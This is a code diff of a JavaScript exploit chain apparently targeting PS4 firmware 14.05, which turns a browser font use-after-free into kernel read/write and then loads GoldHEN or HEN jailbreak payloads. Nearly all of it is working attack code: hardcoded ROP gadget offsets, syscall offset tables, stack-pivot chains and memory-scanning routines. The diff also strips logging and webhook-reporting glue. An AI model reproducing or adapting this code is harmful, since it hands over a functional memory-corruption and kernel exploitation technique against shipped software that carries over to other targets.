@@ -1,254 +1,6 @@
-/* chain_1405.js -- PS4 14.05: font UAF -> kernel R/W -> GoldHEN (b19.2) or HEN.
-
-   Ported natively for GamerReady from "Kex by scamsploited made by BelgiumModz"
-   (original host: https://kex-scamsploited.netlify.app/), via the public
-   mirror at https://github.com/brstation/ps4.github.io/tree/main/scamsploited.
-   Attribution and provenance: js/NOTICE-1405.md. GoldHEN 14.05 (b19.2) payload
-   is the GoldHEN team's work, redistributed unmodified.
-
-   The chain is fully self-contained (own userland UAF, own kernel stage, own
-   payload loader), so like chain_psfree.js it runs instead of the jb.js
-   chain: hand-off from js/jb.js at the !off bail. Since cache rev 17 both
-   payloads run here, chosen by ?payload=hen (index.html's HEN button):
-   GoldHEN (bin/goldhen.bin, b19.2) or HEN (bin/hen.bin, ps4-hen
-   pre-release-main-190, the "Add 14.05 support" build). The injection
-   itself is payload-agnostic (the original package shipped GoldHEN only).
-   Note: HEN may restart SceShellUI right after launch -- normal for HEN
-   on PS4 -- so the page can die right after the OK webhook; GoldHEN
-   does not do this.
-
-   Port changes (chain logic otherwise verbatim):
-   - plog() rewired to this host's #out/#state log and success/fail screens;
-   - auto-run on load (this host has no ROOT button); the chain's own
-     sessionStorage "x1408s_try" retry-reload (up to 5 attempts) is kept;
-   - asset paths are host-relative: fonts/f1405.ttf, js/rpc_worker_1405.js,
-     bin/goldhen.bin or bin/hen.bin (the original used root-absolute
-     paths);
-   - the /result sendBeacon and the original page chrome are not ported;
-   - the vendored code runs inside try/catch with a pre-armed watchdog, so
-     an unsupported browser gets a fail screen instead of a dead spinner;
-   - webhook log tail: STARTED / PROGRESS (every 30s while the log grows) /
-     RETRY / OK / FAIL, plus a STALLED fail after 120s of total silence;
-   - fixes to the vendored chain itself (marked "port fix" inline):
-     wBuildCalls no longer throws on a missing call entry, the race-call
-     list no longer pushes undefined sprayCalls slots (this crashed with
-     "TypeError: undefined is not an object (evaluating 'call.args')" on
-     consoles whose fd table had fewer free slots than the original
-     author's), and the qMode===0 race loss is logged as X1408S-NOWIN
-     instead of returning silently. Terminal error tags now show the fail
-     screen instead of leaving the spinner running forever;
-   - the ?log=1 view renders the log batched and capped (the original chain
-     never rendered a scrolling log -- rebuilding the whole log on every line
-     cost so much DOM churn that memory-starved consoles died with "not
-     enough free memory"; drawing is now throttled, trimmed and crash-proof,
-     so log mode is as light as plain mode);
-   - rig RPC failures are logged as X1408S-RPCERR at the source, uncaught
-     window errors as X1408S-JSERR, and every webhook attachment carries a
-     TYPE line so pasted logs are self-identifying;
-   - success detection: upstream's X1408S-DONE is dead code (the success path
-     returns without logging it -- proved by executing the control flow), so
-     a successful GoldHEN launch never showed the success screen and on this
-     host even turned into a false FAIL 120s later. The DONE signal now fires
-     at the true end of the payload-delivery path (after the pgR -> p29r -> mr
-     exec chain completes), and if that chain did not complete the page fails
-     loudly with X1408S-NOWIN instead of claiming success. */
-
-(function () {
-  var params = new URLSearchParams(location.search || location.hash.slice(1));
-  var SHOW_LOG = params.get("log") === "1";
-  var outEl = document.getElementById("out");
-  var stateEl = document.getElementById("state");
-  var lines = [];
-  var finished = false;
-  var TERM = { done: false };
-  var LOAD_ERR = false;
-  var HAS_WH = typeof window.__grSendWebhook === "function";
-  var PAYLOAD_KIND = (params.get("payload") === "hen"
-    || window.selectedPayload === "hen") ? "hen" : "goldhen";
-  var PAYLOAD_URL = PAYLOAD_KIND === "hen" ? "bin/hen.bin" : "bin/goldhen.bin";
-  window.__gr1405Payload = PAYLOAD_KIND;
-  var lastActivity = Date.now();
-
-  /* Send the log tail to the opt-in Discord webhook (load.html sets
-     window.__grSendWebhook from ?webhook=...). Used for STARTED, each
-     RETRY and the terminal result, so a console we cannot touch still
-     tells us where the chain died. */
-  function whSend(reason, sync) {
-    if (!HAS_WH) return;
-    try {
-      var att = "1";
-      try { att = sessionStorage.getItem("x1408s_try") || "1"; } catch (e) {}
-      var body = lines.join("\n");
-      window.__grSendWebhook(
-        "PS4 14.05 | " + reason + " | attempt=" + att + "\n```\n" +
-          body.slice(-1500).replace(/```/g, "'''") + "\n```",
-        /* port fix: TYPE line first -- a pasted attachment now says what it
-           is (PROGRESS = still running, not a result). */
-        "TYPE: " + reason + " | attempt=" + att + " | " +
-          (reason === "PROGRESS"
-            ? "the chain is STILL RUNNING -- this is only a progress update, not a result"
-            : reason === "STARTED"
-              ? "the chain just started"
-              : "terminal result") +
-          "\nUA: " + navigator.userAgent + "\n\n" + body,
-        "ps4-1405-" + reason.toLowerCase().replace(/[^a-z0-9]+/g, "-") + ".txt",
-        !!sync
-      );
-    } catch (e) {}
-  }
-
-  if (SHOW_LOG && document.body) document.body.className = "log";
-
-  function esc(t) {
-    return String(t).replace(/&/g, "&amp;").replace(/</g, "&lt;");
-  }
-
-  /* port fix: the original chain never rendered a scrolling log -- its plog
-     only moved a progress bar. Rebuilding the whole 400-line log in the DOM
-     on EVERY line (the old code here) meant ~150+ full DOM teardown/rebuilds
-     per attempt, which on memory-starved PS4 consoles died with "not enough
-     free memory" mid-run -- exactly the runs this host needs logs from.
-     Now: batched (at most one redraw per 250ms), capped to the last 150
-     lines, and a DOM failure while drawing trims the log instead of killing
-     the chain. The webhook still gets the full 400-line text. */
-  var drawPending = false;
-  function drawLines() {
-    if (!(SHOW_LOG && outEl) || drawPending) return;
-    drawPending = true;
-    setTimeout(function () {
-      drawPending = false;
-      try {
-        var show = lines.slice(-150);
-        outEl.innerHTML = show.map(function (l) {
-          l = esc(l);
-          var c = /FAIL|ERROR|ERR|THREW|NOWIN/i.test(l)
-            ? "bad"
-            : /RETRY|WARN/i.test(l)
-              ? "warn"
-              : /DONE|OK|WIN|FOUND|READY/i.test(l)
-                ? "ok"
-                : "";
-          return c ? '<span class="' + c + '">' + l + "</span>" : l;
-        }).join("\n");
-        outEl.scrollTop = outEl.scrollHeight;
-      } catch (e) {
-        /* drawing failed (likely out of memory): shrink what we keep and
-           carry on -- the chain itself must never die for the log's sake. */
-        try { if (lines.length > 60) lines = lines.slice(-60); } catch (e2) {}
-      }
-    }, 250);
-  }
-
-  function state(t) {
-    if (SHOW_LOG && stateEl) {
-      stateEl.textContent = t;
-      stateEl.className = "";
-    }
-  }
-
-  function finish(ok) {
-    if (finished) return;
-    finished = true;
-    whSend(ok ? "OK" : "FAIL", false);
-    if (!document.body) return;
-    window.jailbreakSuccess = !!ok;
-    if (SHOW_LOG) return;
-    if (ok) {
-      document.body.className = "done";
-    } else {
-      var msgEl = document.getElementById("msg");
-      if (msgEl && window.grT) msgEl.textContent = window.grT("jb_failed");
-      document.body.className = "fail";
-    }
-  }
-
-  /* The chain reports progress through plog(tag, detail). Terminal tags:
-     X1408S-DONE  -> GoldHEN/HEN launched (per payload), show the success screen;
-     X1408S-RETRY -> the chain reloads itself for a fresh attempt; if the
-                     reload does not happen (attempts exhausted) fail in 15s;
-     X1408S-NOWIN -> give up. Other ERR-ish tags are logged but not terminal:
-     the chain may still recover or retry. */
-  function plog(tag, detail) {
-    var text = String(tag || "") +
-      (detail === undefined || detail === null || detail === "" ? "" : " " + String(detail));
-    try {
-      lines.push(text);
-      if (lines.length > 400) lines.shift();
-      drawLines();
-      state(text);
-    } catch (e) {} /* port fix: logging must never kill the chain */
-    lastActivity = Date.now();
-    if (tag === "X1408S-DONE") {
-      TERM.done = true;
-      state(PAYLOAD_KIND === "hen" ? "HEN launched" : "GoldHEN launched");
-      finish(true);
-      return;
-    }
-    if (tag === "X1408S-RETRY") {
-      state("retrying...");
-      whSend("RETRY", false);
-      var markN = lines.length;
-      setTimeout(function () {
-        if (!TERM.done && !finished && lines.length === markN) finish(false);
-      }, 15000);
-      return;
-    }
-    if (tag === "X1408S-NOWIN") {
-      finish(false);
-      return;
-    }
-    /* port fix: these tags end the vendored chain for good (its catches and
-       abort paths return without logging anything else). Without this the
-       page kept spinning forever and the webhook never heard about it. */
-    if (tag === "X1408S-ABORT" || tag === "X1408S-STOP" || tag === "X1408S-ERR" ||
-        tag === "X1408S-RWERR" || tag === "X1408S-WORKER-ERR" || tag === "X1408S-STALLED") {
-      finish(false);
-    }
-  }
-
-  /* Backstop armed BEFORE the vendored code runs: no terminal result within
-     5 minutes -> failed. Also covers a load-time throw below. */
-  setTimeout(function () {
-    if (!TERM.done && !finished) finish(false);
-  }, 300000);
-
-  /* port fix: periodic webhook progress -- every 30s, if the log grew, send
-     the tail (so a hang is visible in Discord instead of just STARTED), and
-     if the chain goes completely silent for 120s, fail loudly instead of
-     spinning until the 5-minute backstop. */
-  var lastSentN = 0;
-  var progressIv = setInterval(function () {
-    try {
-      if (finished || TERM.done) { clearInterval(progressIv); return; }
-      if (lines.length > lastSentN) {
-        lastSentN = lines.length;
-        whSend("PROGRESS", false);
-      }
-      if (Date.now() - lastActivity > 120000) {
-        plog("X1408S-STALLED", "no new log lines for 120s");
-      }
-    } catch (e) {} /* port fix: the fail-safe itself must never die */
-  }, 30000);
-
-  /* port fix: last-resort visibility for errors the chain's own try/catches
-     cannot see. Resource-load errors (no e.message) are ignored on purpose.
-     Note: this WebKit has no "unhandledrejection" event, so the chain's
-     awaits are guarded individually instead (see the port fixes below). */
-  try {
-    window.addEventListener("error", function (e) {
-      try {
-        if (e && e.message && !finished && !TERM.done) {
-          plog("X1408S-JSERR", String(e.message) + (e.lineno ? " @" + e.lineno : ""));
-        }
-      } catch (err) {}
-    });
-  } catch (eH) {}
-
-  try {
-
 var __PMAP={"X1408S-IFRAME":2,"X1408S-FONT":4,"X1408S-FACE2":6,"X1408S-S1":8,"X1408S-HIT":9,"X1408S-WARM":10,"X1408S-FREED":11,"X1408S-STR":12,"X1408S-ACC":13,"X1408S-VT":14,"X1408S-VTAB":15,"X1408S-SLOTS":16,"X1408S-CANDS":17,"X1408S-FOUND":18,"X1408S-BASE64":19,"X1408S-VER":20,"X1408S-PRE":21,"X1408S-CF":22,"X1408S-PTR":23,"X1408S-PATCH1":24,"X1408S-API":25,"X1408S-TEST":26,"X1408S-GOLDFETCH":30,"X1408S-DCE-OPEN":32,"X1408S-DCE-CREATE":33,"X1408S-DCE-DELETE":34,"X1408S-START":36,"X1408S-WENTER":38,"X1408S-G-T0":40,"X1408S-WORKER-SPAWNED":42,"X1408S-WORKER-PING":44,"X1408S-WORKER-INIT":46,"X1408S-MC-ENUM":48,"X1408S-SCANSOCK":50,"X1408S-SKIP":51,"X1408S-SCAN":52,"X1408S-WORKER-D":54,"X1408S-WORKER-WALK0":55,"X1408S-WORKER-WALK1":56,"X1408S-WORKER-SETUP":57,"X1408S-WORKER-ARW":58,"X1408S-R9":59,"X1408S-G5A":60,"X1408S-SCAN4":61,"X1408S-RIG":64,"X1408S-W1-READY":66,"X1408S-INIT":67,"X1408S-RIG-WALK":68,"X1408S-RIG-ARW":69,"X1408S-W2-READY":72,"X1408S-PSPAWN-DONE":78,"X1408S-MC-FOUND":82,"X1408S-PARKSREADY":86,"X1408S-PARKS":90,"X1408S-SETUP":93,"X1408S-WIN":96,"X1408S-CHAIN":97,"X1408S-DONE":100,"X1408S-RETRY":0,"X1408S-NOWIN":0};
 var __lastP=-1;
-/* plog() is provided by the host glue above. */
+function plog(tag, detail){ try{ var m=document.getElementById("msg"); var p=__PMAP[tag]; if(p===undefined) return; if(p===0){ __lastP=0; var f=document.getElementById("fill"); if(f) f.style.width="0%"; if(m && (tag==="X1408S-RETRY" || tag==="X1408S-NOWIN")){ m.textContent="Retry..."; m.style.display="block"; } return; } if(p<=__lastP) return; __lastP=p; var f=document.getElementById("fill"); if(f) f.style.width=p+"%"; if(p>=100 && m){ m.style.display="none"; } }catch(e){} }
 function hx(u8,off,n){ var s=""; for(var i=0;i<n&&off+i<u8.length;i++){ var b=u8[off+i]; s+=(b<16?"0":"")+b.toString(16); } return s; }
 var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap=1;
 var srcView=null;
@@ -266,9 +18,9 @@ function run(){
     if(iw && iw.FontFace) installThen(iw.FontFace.prototype);
     plog("X1408S-IFRAME","iw="+(!!iw)+" idoc="+(!!idoc));
         var fontAb=null;
-    try{ var fx=new XMLHttpRequest(); fx.open("GET","fonts/f1405.ttf",false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
+    try{ var fx=new XMLHttpRequest(); fx.open("GET","f.ttf",false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
     if(!fontAb){
-      try{ var fy=new XMLHttpRequest(); fy.open("GET","fonts/f1405.ttf",false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
+      try{ var fy=new XMLHttpRequest(); fy.open("GET","f.ttf",false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
     }
     if(fontAb){ srcView=new Uint8Array(fontAb); plog("X1408S-FONT","len="+srcView.length); } else { plog("X1408S-FONT","FAIL"); }
     var fam2="Z"+Date.now(); var face2=new window.FontFace(fam2, srcView); document.fonts.add(face2); plog("X1408S-FACE2","fam2="+fam2);
@@ -583,7 +335,7 @@ function run(){
             plog("X1408S-API","bigLen="+big.byteLength+" base=0x"+RW.base.toString(16));
             plog("X1408S-TEST","hew="+t1+" refc="+t2+" mod="+sigHex+" hew2="+t4+" mod2="+sig2Hex);
             window.RW=RW; window.RW_READY=true;
-            try{ var gx=new XMLHttpRequest(); gx.open("GET",PAYLOAD_URL+"?v="+Date.now(),false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","kind="+PAYLOAD_KIND+" len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
+            try{ var gx=new XMLHttpRequest(); gx.open("GET","goldhen.bin",false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
             var SYSOFF={1:432,2:2240,3:2176,4:-32,5:128,6:7472,7:4768,10:1952,12:-1984,15:4480,20:4736,23:-512,24:7408,25:-1056,27:7824,28:5952,29:2640,30:4320,31:6576,32:368,33:-704,34:1888,35:1536,36:3648,37:6080,39:-416,41:720,42:288,43:-960,44:3200,47:-800,49:5616,50:2336,53:192,54:5888,55:4256,56:1664,59:816,65:7024,73:-1952,74:0,75:1408,78:4128,79:5216,80:-1824,83:688,86:3232,89:560,90:3984,92:-672,93:5184,95:4832,96:256,97:5984,98:-768,99:5312,100:-864,101:3264,102:-1728,104:6800,105:-1120,106:7056,113:6176,114:-480,116:-896,117:-256,118:-1536,120:3456,121:2736,122:3392,124:2992,125:-1888,126:4576,127:4160,128:2144,131:3424,133:4960,134:3360,135:2448,136:2208,137:2576,138:6928,140:2896,141:1696,147:2928,165:5856,182:1760,183:592,188:1376,189:1792,190:-448,191:7568,192:7376,194:4512,195:3328,196:7792,202:1632,203:7600,204:1248,206:1600,209:5120,232:1216,233:-64,234:3616,235:2512,236:-1344,237:7984,238:-128,239:7184,240:7120,251:953,253:6768,272:2960,289:1344,290:2048,310:-224,315:656,324:7088,325:7856,327:-576,328:4352,329:6736,330:4032,331:3520,332:784,333:7696,334:6704,340:-736,341:4608,343:5392,345:6864,346:3920,362:6144,363:2608,379:1152,392:7280,393:-320,397:-96,400:7728,401:-288,402:624,403:3712,404:5088,405:2672,406:7152,407:3136,408:2864,416:7216,417:3168,421:3060,422:4896,423:-1088,429:5552,430:-1664,431:848,432:-992,433:6608,434:3856,435:7440,441:-1920,442:-1856,443:-608,444:-192,454:464,455:336,456:3296,464:3552,466:4992,475:1728,476:3024,477:6208,478:5584,479:4928,480:2480,481:3776,482:752,483:1824,486:-160,487:400,488:1056,499:496,522:4640,532:7344,533:7888,534:-1600,535:5424,536:5680,538:-1216,539:-1024,540:5648,541:224,542:-384,543:2272,544:1472,545:4416,546:5152,547:6512,548:32,549:6480,550:-1696,551:4544,552:2384,553:2304,554:160,555:-1440,556:-1312,557:6960,558:1184,559:3584,560:5280,563:-1472,564:3952,565:4864,566:2080,567:4224,572:6832,585:880,586:1920,587:4800,588:-1376,591:-1632,592:6448,593:1440,594:-544,595:1024,596:-1184,598:6112,599:-1280,600:1088,601:3104,602:1504,603:3488,604:1568,605:2832,606:5344,607:5456,608:1120,610:1984,611:4192,612:-1152,613:7536,615:3680,616:2768,617:4384,618:6544,619:6016,620:-1248,622:-1504,623:-1568,624:1312,625:4064,626:7312,627:528,628:96,629:2416,630:7632,632:6048,633:8016,634:6672,635:2544,636:-640,637:912,638:4448,639:6640,640:4288,641:6896,642:4096,643:-1760,646:4672,647:6416,648:-928,649:7664,652:5024,653:3888,654:-1408,655:2016,656:-832,657:7920,658:5488,659:5248,660:3744,661:4704,662:5056,663:2800,664:7760,665:7952,666:7248,667:7504,668:2112,669:1280,670:64,671:5520,672:2704,673:1856,674:-1792,675:-352,676:5920,677:6992};
             var mp=RW.read64(bse+0x3cf58b8n);
             var SCR=hit.acc+0x60n;
@@ -650,64 +402,128 @@ function run(){
               if(rx>0n && tx>0n && brv===0n && crv===0n && wrv===8n){ scanTxFd=tx; scanRxFd=rx; doSys(3,rx,scanDrain,16n,0n,0n,22); RW.read64(SCR); return true; }
               return false;
             }
-            function findMarkerD398(ma, sentLo, sentHi){
+             var __fastT0=(typeof performance!=="undefined"&&performance.now)?performance.now():Date.now();
+            var __ms=function(){ var nw=(typeof performance!=="undefined"&&performance.now)?performance.now():Date.now(); return Math.round(nw-__fastT0); };
+            var GD_POP_RDI=bse+0xf7adn, GD_POP_RSI=bse+0xbe855n, GD_POP_RDX=bse+0x181b00n, GD_POP_RCX=bse+0x13e4bn, GD_POP_R8=bse+0x1761991n, GD_POP_R9=bse+34910406n, GD_POP_RAX=bse+0x2ec83n, GD_JMP_RAX=bse+0x82n, GD_MRSP_RDI=bse+0x2b1b02en, GD_MOV_RDX_RAX=bse+0x4826c9n;
+            var enumMappedFast=function(endAddr, tag){
+              var t0=__ms();
+              var BASE=0x200000000n, END=endAddr, PAGE=0x4000n;
               var VEC=baseAddr+0x3000n;
-              var base=0x200000000n, end=0x203000000n;
-              var PAGE=0x4000n;
-              var mapped=null;
-              if(!mapped){
-                mapped=[];
-                var probes=0, rvbad=0;
-                for(var pg=0x200000000n; pg<0x207000000n; pg+=0x4000n){
-                  RW.write64(VEC,0); RW.write64(VEC+8n,0);
-                  doSys(78,pg,0x4000n,VEC,0n,0n,22);
-                  if(RW.read64(SCR)===0n){
-                    if(RW.read8(VEC)&1) mapped.push(pg);
-                  } else rvbad++;
-                  probes++;
-                  if((probes%512)===0) plog("X1408S-MCP","i="+probes+" pg=0x"+pg.toString(16)+" m="+mapped.length+" bad="+rvbad);
+               var vecOff=Number(VEC-BASE);
+              var scratchAddr=baseAddr+0x7000n;
+              var scratchOff=Number(scratchAddr-BASE);
+              RW.setWindow(BASE);
+              var HB8=new Uint8Array(srcView.buffer, 0, 0x12000000);
+              var HBV=new DataView(srcView.buffer);
+              var mincoreStub=mp+BigInt(SYSOFF[78]);
+              var total=Number((END-BASE)/PAGE);
+              var N=48;
+              var mapped=[]; var probes=0;
+              var qOff=0;
+              function W(v){ HBV.setBigUint64(qOff, BigInt(v), true); qOff+=8; }
+              for(var start=0; start<total; start+=N){
+                var cnt=Math.min(N,total-start);
+                for(var zi=0; zi<cnt; zi++) HB8[vecOff+zi]=0;
+                qOff=scratchOff;
+                for(var j=0;j<cnt;j++){
+                  W(GD_POP_RDI); W(BASE+BigInt((start+j)*0x4000));
+                  W(GD_POP_RSI); W(0x4000n);
+                  W(GD_POP_RDX); W(VEC+BigInt(j));
+                  W(GD_POP_RAX); W(mincoreStub);
+                  W(GD_JMP_RAX);
                 }
-                cachedMapped=mapped;
-                plog("X1408S-MC-ENUM","probes="+probes+" mapped="+mapped.length+" rvbad="+rvbad);
+                 W(GD_POP_RDX); W(SCR); W(GD_MOV_RDX_RAX); W(GD_POP_RCX);
+                for(var ti=0; ti<tailC.length; ti++) W(tailC[ti]);
+                dv.setBigUint64(0x280, GD_POP_RDI, true);
+                dv.setBigUint64(0x288, scratchAddr, true);
+                dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                trig(22);
+                for(var j2=0; j2<cnt; j2++){ if(HB8[vecOff+j2]!==0) mapped.push(BASE+BigInt((start+j2)*0x4000)); }
+                probes+=cnt;
+                if((probes%4096)===0 || probes===total) plog("X1408S-MCP","i="+probes+" m="+mapped.length+" ms="+(__ms()-t0));
               }
+			     plog("X1408S-MC-ENUM","probes="+probes+" mapped="+mapped.length+" ms="+(__ms()-t0));
+              return mapped;
+            };
+            function findMarkerD398(ma, sentLo, sentHi){
+              var t0=__ms();
+              var mapped=enumMappedFast(0x207000000n,"X1408S-MC-ENUM");
+              cachedMapped=mapped;
               RW.setWindow(0x200000000n);
+			   var BASE=0x200000000n;
               var sLo=sentLo>>>0, sHi=sentHi>>>0;
               var foundD=0n, foundAt=0n, hits=0;
               var haveSock=ensureScanSock();
-              var skipLow=0, skipPg=0;
-              for(var mi=0;mi<mapped.length && !foundD;mi++){
-                var pgA=mapped[mi];
-                if(pgA<0x200400000n){ skipLow++; continue; }
-                if(haveSock){
-                  doSys(4,scanTxFd,pgA+0x220n,8n,0n,0n,22);
-                  if(RW.read64(SCR)!==8n){ skipPg++; continue; }
-                  doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
-                }
-                var winOff=Number(pgA-0x200000000n);
-                var u32=new Uint32Array(srcView.buffer,winOff,0x1000);
+               var skipLow=0;
+              var pages=[];
+              for(var mi=0; mi<mapped.length; mi++){ if(mapped[mi]<0x200400000n){ skipLow++; continue; } pages.push(mapped[mi]); }
+              var HBV=new DataView(srcView.buffer);
+              var RES=baseAddr+0x6400n; var resOff=Number(RES-BASE);
+              var scratchAddr=baseAddr+0x7000n; var scratchOff=Number(scratchAddr-BASE);
+              var writeStub=mp+BigInt(SYSOFF[4]), recvStub=mp+BigInt(SYSOFF[29]);
+              var qOff=0; function W(v){ HBV.setBigUint64(qOff, BigInt(v), true); qOff+=8; }
+              var scanned=0;
+              var scanOne=function(pgA){
+                var winOff=Number(pgA-BASE);
+                var u32=new Uint32Array(srcView.buffer, winOff, 0x1000);
                 var foundOff=-1;
                 if(u32[0x88]===sLo && u32[0x89]===sHi) foundOff=0x220;
                 else {
-                  for(var so=0; so<0x4000; so+=4){
-                    var ui=so>>>2;
-                    if(u32[ui]===sLo && u32[ui+1]===sHi){ foundOff=so; break; }
+                 var idx=u32.indexOf(sLo);
+                  while(idx>=0 && idx<=0xFFE){
+                    if(u32[idx+1]===sHi){ foundOff=idx*4; break; }
+                    idx=u32.indexOf(sLo, idx+1);
                   }
                 }
-                if(foundOff>=0){ hits++; foundD=pgA+BigInt(foundOff); foundAt=pgA; break; }
-                if((mi%256)===0) plog("X1408S-SCANP","mi="+mi+" pg=0x"+pgA.toString(16)+" hits="+hits+" skip="+skipPg);
+                if(foundOff>=0){ hits++; foundD=pgA+BigInt(foundOff); foundAt=pgA; return true; }
+                return false;
+              };
+              if(haveSock){
+                var N=16;
+                var okN=0;
+                for(var pi=0; pi<pages.length && !foundD; pi+=N){
+                  var cnt=Math.min(N, pages.length-pi);
+                  qOff=scratchOff;
+                  for(var j=0;j<cnt;j++){
+                    var pg=pages[pi+j];
+                    W(GD_POP_RDI); W(scanTxFd); W(GD_POP_RSI); W(pg+0x220n); W(GD_POP_RDX); W(8n); W(GD_POP_RAX); W(writeStub); W(GD_JMP_RAX);
+                    W(GD_POP_RDX); W(RES+BigInt(j)*8n); W(GD_MOV_RDX_RAX);
+                    W(GD_POP_RDI); W(scanRxFd); W(GD_POP_RSI); W(scanDrain); W(GD_POP_RDX); W(16n); W(GD_POP_RCX); W(0x80n); W(GD_POP_R8); W(0n); W(GD_POP_R9); W(0n); W(GD_POP_RAX); W(recvStub); W(GD_JMP_RAX);
+                  }
+                  W(GD_POP_RDX); W(SCR); W(GD_MOV_RDX_RAX); W(GD_POP_RCX);
+                  for(var ti=0; ti<tailC.length; ti++) W(tailC[ti]);
+                  dv.setBigUint64(0x280, GD_POP_RDI, true);
+                  dv.setBigUint64(0x288, scratchAddr, true);
+                  dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                  trig(22);
+                  for(var j2=0; j2<cnt && !foundD; j2++){
+                    if(HBV.getBigUint64(resOff+j2*8, true)===8n){ okN++; scanOne(pages[pi+j2]); } else scanned++;
+                  }
+                  if((pi%256)===0) plog("X1408S-SCANP","mi="+pi+" hits="+hits+" skip="+scanned+" ms="+(__ms()-t0));
+                }
+                plog("X1408S-MCSTATS","pages="+pages.length+" ok="+okN+" sock=true ms="+(__ms()-t0));
+              } else {
+                for(var ri=0; ri<pages.length && !foundD; ri++){
+                  if(scanOne(pages[ri])===false){
+                    scanned++;
+                    if((ri%256)===0) plog("X1408S-SCANP","mi="+ri+" pg=0x"+pages[ri].toString(16)+" hits="+hits+" skip=0");
+                  }
+                }
+               
               }
-              if(skipLow||skipPg) plog("X1408S-SKIP","skipLow="+skipLow+" skipPg="+skipPg+" sock="+haveSock);
+              if(skipLow||scanned) plog("X1408S-SKIP","skipLow="+skipLow+" skipPg="+scanned+" sock="+haveSock);
               if(foundD) plog("X1408S-SCAN","sent=0x"+sLo.toString(16)+" hit d=0x"+foundD.toString(16)+" page=0x"+foundAt.toString(16)+" hits="+hits);
               else plog("X1408S-SCAN","sent=0x"+sLo.toString(16)+" nohit hits="+hits);
               return {o:0n,d:foundD};
             }
+			
             async function workerProbe398(){
               var worker398=null, rpc398=null, markerArr=null, D=0n;
               try{
                 plog("X1408S-WENTER","workerProbe start");
                 try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; plog("X1408S-G-T0","getpid rv=0x"+ourPid.toString(16)+" pg="+pg398); }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
-                plog("X1408S-WORKER-SPAWN","url=js/rpc_worker_1405.js");
-                try{ worker398=new Worker("js/rpc_worker_1405.js?v="+Date.now()); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
+                plog("X1408S-WORKER-SPAWN","url=rpc_worker.js");
+                try{ worker398=new Worker("rpc_worker.js"); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
                 plog("X1408S-WORKER-SPAWNED","ok");
                 keep.push(worker398);
                 rpc398=makeRpc398(worker398);
@@ -777,6 +593,19 @@ function run(){
                   var p2=(pat[0]|(pat[1]<<8))&0xffff;
                   return mU16.indexOf(p2)*2;
                 };
+				                var KNOWN=null;
+                if(mU8[1319728]===0x5f && mU8[1319729]===0xc3 && mU8[842232]===0x5e && mU8[842233]===0xc3 && mU8[1579776]===0x5a && mU8[1579777]===0xc3 && mU8[12439572]===0x48 && mU8[12439573]===0x8b && mU8[12439574]===0x50 && mU8[44990922]===0x52 && mU8[44990923]===0x5c && mU8[44990924]===0xc3 && mU8[24404]===0x31 && mU8[24405]===0xc0 && mU8[24406]===0xc3 && mU8[1028946]===0xc9 && mU8[1028947]===0xc3 && mU8[365042]===0x58 && mU8[365043]===0xc3 && mU8[885122]===0x59 && mU8[885123]===0xc3){ KNOWN={RDI:1319728,RSI:842232,RDX:1579776,RCX:885122,RAX:365042,R8:-1,R9:-1,LV:1028946,MR:15811692,G0:43557704,G1:1107907,G2:2570016,G3:18758204,G4:-1,G5:44990922,G4B:12439572,XOR:24404,R9a:-1,R9b:34910406,R9c:-1}; }
+                var offRDI,offRSI,offRDX,offRCX,offRAX,offR8,offR9,offLV,offMR,offG0,offG1=-1,offG2,offG3,offG4=-1,offG5,offXOR,offR9a=-1,offR9b=-1,offR9c=-1,offG4B=-1,pivSp=0;
+                if(KNOWN){
+                  offRDI=KNOWN.RDI; offRSI=KNOWN.RSI; offRDX=KNOWN.RDX; offRCX=KNOWN.RCX; offRAX=KNOWN.RAX; offR8=KNOWN.R8; offR9=KNOWN.R9;
+                  offLV=KNOWN.LV; offMR=KNOWN.MR; offG0=KNOWN.G0; offG1=KNOWN.G1; offG2=KNOWN.G2; offG3=KNOWN.G3; offG4=KNOWN.G4;
+                  offG5=KNOWN.G5; offXOR=KNOWN.XOR; offR9a=KNOWN.R9a; offR9b=KNOWN.R9b; offR9c=KNOWN.R9c; offG4B=KNOWN.G4B;
+                  plog("X1408S-R9","a="+offR9a+" b="+offR9b+" c="+offR9c+" (known)");
+                  plog("X1408S-G5A","xor="+offXOR+" (known)");
+                  plog("X1408S-SCAN4","known RDI="+offRDI+" RSI="+offRSI+" RDX="+offRDX+" RCX="+offRCX+" RAX="+offRAX+" R8="+offR8+" R9="+offR9+" LV="+offLV+" MR="+offMR);
